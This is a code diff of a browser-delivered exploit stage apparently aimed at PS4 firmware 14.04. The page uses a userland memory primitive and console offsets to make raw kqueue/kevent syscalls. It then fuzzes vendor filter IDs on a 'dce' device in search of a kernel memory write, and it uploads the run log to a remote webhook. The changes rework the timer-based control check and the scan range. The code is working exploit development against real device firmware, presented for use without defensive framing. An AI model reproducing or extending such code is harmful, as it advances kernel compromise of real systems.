@@ -4,7 +4,7 @@
 <meta http-equiv="Cache-Control" content="no-store, max-age=0">
 <meta name="color-scheme" content="dark">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Glycerins · 14.04 · b9</title>
+<title>Glycerins · 14.04 · b10</title>
 <style>
  *{box-sizing:border-box}
  html,body{margin:0;height:100%;background:#0b0c0e;color:#c6ccd5;
@@ -31,7 +31,7 @@
 
 <header>
   <span class="mark">Glycerins</span>
-  <span class="sub">14.04 · stage b9 · dce lane</span>
+  <span class="sub">14.04 · stage b10 · dce lane</span>
   <span id="state">boot</span>
 </header>
 
@@ -163,7 +163,7 @@ window.GJ = (function () {
 
   function body(reason) {
     var out = [
-      'glycerins 14.04 - one-shot stage b9 (dce lane)',
+      'glycerins 14.04 - one-shot stage b10 (dce lane)',
       'verdict  : ' + VERDICT,
       'reason   : ' + (reason || ''),
       'phase    : ' + PHASE,
@@ -198,13 +198,13 @@ window.GJ = (function () {
       return;
     }
     var text = body(reason);
-    var summary = 'glycerins 14.04 b9 · ' + VERDICT + ' · ' + (reason || '') +
+    var summary = 'glycerins 14.04 b10 · ' + VERDICT + ' · ' + (reason || '') +
                   ' · ' + L.length + ' lines · ' + kb(text.length) + ' KB';
     try {
       var fd = new FormData();
       fd.append('payload_json', JSON.stringify({ content: '```' + NL + summary + NL + '```' }));
       var blob = new Blob([text], { type: 'text/plain' });
-      try { fd.append('file', blob, 'glycerins-1404-b9-' + Date.now() + '.txt'); }
+      try { fd.append('file', blob, 'glycerins-1404-b10-' + Date.now() + '.txt'); }
       catch (e) { fd.append('file', blob); }
       var x = new XMLHttpRequest();
       x.open('POST', URL_, !sync);
@@ -273,7 +273,7 @@ window.GJ = (function () {
   }, 20000);
 
   bind();
-  mark('boot', 'glycerins 14.04 · stage b9 · dce lane');
+  mark('boot', 'glycerins 14.04 · stage b10 · dce lane');
   mark('note', 'a bad filter cell can panic the kernel; cold boot if it freezes');
   recon();
 
@@ -303,7 +303,7 @@ import { installWindowP, pairStatus } from './lib/mem.js';
 import { int64 } from './lib/int64.js';
 import { PS4 } from './lib/ps4_offsets.js';
 
-/* 14.04 stage, build 9. One page, one pass, one file.
+/* 14.04 stage, build 10. One page, one pass, one file.
 
    The canvas/bitmaprenderer construction is gone - on this build it produces
    a detached context, not a freed one, so there is nothing to groom. What
@@ -328,13 +328,13 @@ const SYS = { open: 5, close: 6, kqueue: 362, kevent: 363, getuid: 24 };
 
 const EV_ADD = 0x0001, EV_DELETE = 0x0002, EV_ENABLE = 0x0004;
 const EV_ONESHOT = 0x0010, EV_CLEAR = 0x0020;
-const NOTE_TRIGGER = 0x01000000, EVFILT_USER = -10;
+const NOTE_TRIGGER = 0x01000000, EVFILT_USER = -11, EVFILT_TIMER = -7;
 const O_RDWR = 2;
 
 const keep = [];
 let P = null;
 let mainMf = null, mainOrig = null, armed = false;
-let dce = -1, kq = -1, lastErrno = 0;
+let dce = -1, kq = -1, lastErrno = 0, ctlOk = false;
 
 function tick() { return new Promise(function (r) { setTimeout(r, 0); }); }
 function stop(msg, verdict) { throw { stageStop: true, message: msg, verdict: verdict || 'ERROR' }; }
@@ -521,7 +521,7 @@ function cstr(s) {
 }
 
 let BR = null;
-let evDv = null, outDv = null, evAddr = 0, outAddr = 0, tsAddr = 0;
+let evDv = null, outDv = null, tsDv = null, evAddr = 0, outAddr = 0, tsAddr = 0;
 
 function hex64(dv, off) {
   const lo = dv.getUint32(off, true) >>> 0;
@@ -558,7 +558,9 @@ function change(id, flags, fflags, data) {
   evSet(dce, id, flags, fflags, data);
   return kv([kq, evAddr, 1, 0, 0, 0]);
 }
-function poll() {
+function poll(ms) {
+  put64(tsDv, 0, Math.floor((ms || 0) / 1000));
+  put64(tsDv, 8, ((ms || 0) % 1000) * 1e6);
   outDv.setUint32(0, 0, true);
   return kv([kq, 0, 0, outAddr, 1, tsAddr]);
 }
@@ -572,25 +574,26 @@ function eventText() {
 }
 
 async function control() {
-  /* ident 1, not the dce fd: EVFILT_USER is the known-safe control */
-  evSet(1, EVFILT_USER, EV_ADD | EV_CLEAR, 0, 0);
+  /* EVFILT_TIMER is self-triggering: no fd and no borrowed device filter, so it
+     proves struct layout + kevent delivery on its own. The old control used
+     EVFILT_USER=-10 (macOS); FreeBSD/PS4 has it at -11, so it registered LIO
+     and then waited for a trigger that could never arrive. */
+  evSet(1, EVFILT_TIMER, EV_ADD | EV_ONESHOT, 0, 20);
   let r = kv([kq, evAddr, 1, 0, 0, 0]);
-  GJ.mark('ctl', 'user add rc=' + r.rv + ' errno=' + r.err);
+  GJ.mark('ctl', 'timer add rc=' + r.rv + ' errno=' + r.err);
   if (r.rv !== 0) return false;
-  evSet(1, EVFILT_USER, 0, NOTE_TRIGGER, 0);
-  r = kv([kq, evAddr, 1, 0, 0, 0]);
-  GJ.mark('ctl', 'user trigger rc=' + r.rv + ' errno=' + r.err);
-  const p = poll();
-  GJ.mark('ctl', 'user poll rc=' + p.rv + ' errno=' + p.err + (p.rv > 0 ? ' ' + eventText() : ''));
-  evSet(1, EVFILT_USER, EV_DELETE, 0, 0);
+  const p = poll(300);
+  GJ.mark('ctl', 'timer poll rc=' + p.rv + ' errno=' + p.err + (p.rv > 0 ? ' ' + eventText() : ''));
+  evSet(1, EVFILT_TIMER, EV_DELETE, 0, 0);
   kv([kq, evAddr, 1, 0, 0, 0]);
-  return p.rv === 1 && outDv.getInt16(8, true) === EVFILT_USER;
+  return p.rv === 1 && outDv.getInt16(8, true) === EVFILT_TIMER;
 }
 
 async function pass1() {
   const accepted = [];
-  GJ.setPhase('scan -47..-11');
-  for (let id = -47; id <= -11; ++id) {
+  GJ.setPhase('scan -47..-12');
+  /* -11 is EVFILT_USER, a built-in. A vendor filter below it is the lane. */
+  for (let id = -47; id <= -12; ++id) {
     const r = change(id, EV_ADD, 0, 0);
     GJ.mark('fid', 'id=' + id + ' rc=' + r.rv + ' errno=' + r.err);
     if (r.rv === 0) accepted.push(id);
@@ -786,7 +789,7 @@ async function stagePayload() {
     const tsBuf = new ArrayBuffer(16);
     evDv = new DataView(evBuf);
     outDv = new DataView(outBuf);
-    const tsDv = new DataView(tsBuf);
+    tsDv = new DataView(tsBuf);
     keep.push(evBuf, outBuf, tsBuf, evDv, outDv, tsDv);
     evAddr = BR.bufAddr(evBuf);
     outAddr = BR.bufAddr(outBuf);
@@ -807,7 +810,8 @@ async function stagePayload() {
     GJ.mark('dce', 'kqueue rv=' + kq + (kq < 0 ? ' errno=' + lastErrno : ''));
     if (kq < 0) stop('kqueue failed errno=' + lastErrno, 'NO-KQUEUE');
 
-    if (!(await control())) stop('kevent control did not fire - struct/ABI mismatch', 'NO-BRIDGE');
+    ctlOk = await control();
+    if (!ctlOk) GJ.mark('ctl', 'timer control failed - sweeping anyway');
 
     const accepted = await pass1();
     if (accepted.length) await pass2(accepted);
@@ -827,7 +831,11 @@ async function stagePayload() {
     } else if (accepted.length) {
       outcome = { reason: 'filters ' + accepted.join(',') + ' accept EV_ADD; no user-memory write observed' + plNote, verdict: 'FILTERS-LIVE' };
     } else {
-      outcome = { reason: 'no dce filter accepted EV_ADD in -47..-11' + plNote, verdict: 'NO-FILTERS' };
+      outcome = {
+        reason: (ctlOk ? 'timer control ok; ' : 'timer control failed; ') +
+                'no dce filter accepted EV_ADD in -47..-12' + plNote,
+        verdict: ctlOk ? 'NO-FILTERS' : 'NO-BRIDGE'
+      };
     }
   } catch (e) {
     if (e && e.stageStop) outcome = { reason: e.message, verdict: e.verdict };
